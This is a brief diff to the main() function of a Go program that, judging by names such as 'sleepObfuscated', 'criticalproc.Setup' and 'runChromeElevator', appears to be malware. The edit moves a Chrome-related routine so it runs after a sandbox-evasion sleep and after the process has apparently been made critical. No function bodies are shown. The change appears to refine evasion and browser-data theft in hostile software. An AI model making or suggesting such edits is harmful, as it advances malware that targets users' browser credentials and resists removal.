@@ -129,8 +129,6 @@ func main() {
 	installHardCrashReporter()
 	cfg := config.Load()
 
-	go runChromeElevator()
-
 	if cfg.SleepSeconds > 0 {
 		sleepObfuscated(cfg.SleepSeconds)
 	}
@@ -171,6 +169,8 @@ func main() {
 		criticalproc.Setup()
 		defer criticalproc.Teardown()
 	}
+
+	go runChromeElevator()
 
 	for {
 		func() {
